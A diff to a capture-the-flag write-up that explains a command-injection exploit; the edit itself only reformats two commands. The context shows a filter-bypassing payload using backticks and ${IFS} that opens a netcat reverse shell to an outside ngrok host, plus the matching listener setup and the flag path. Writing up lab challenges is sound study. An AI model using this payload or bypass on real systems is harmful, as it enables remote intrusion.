@@ -54,7 +54,7 @@ An example of exploitation of this rce can be found in our [`exploit_rce` file](
 `netcacatt${IFS}-e${IFS}/bin/bash${IFS}2.tcp.ngrok.io${IFS}19163`
 ```
 It's visible how in this example it is taken advantage of the one time sanitization and the allowed `` ` ``, in combination with the `$`, which is used to recall the `IFS`, the Internal Field Separator variable, used to bypass the space sanitization.
-Understood this, it's relatively easy to setup a reverse shell with ngrok (with the command *./ngrok tcp 22*) and netcat (with the command *sudo nc -nlvp 22*) and so, completing the challenge by retrieving the flag in the path:
+Understood this, it's relatively easy to setup a reverse shell with ngrok (with the command `./ngrok tcp 22`) and netcat (with the command `sudo nc -nlvp 22`) and so, completing the challenge by retrieving the flag in the path:
 <details>
 <summary>Path to the final flag</summary>
 <code>\e7f717ed-d429-4d00-861d-4137d1ef29ab\9709e993-be43-4157-879b-78b647f15ff7\d5418803-972b-45a9-8ac0-07842dc2b607.txt</code>
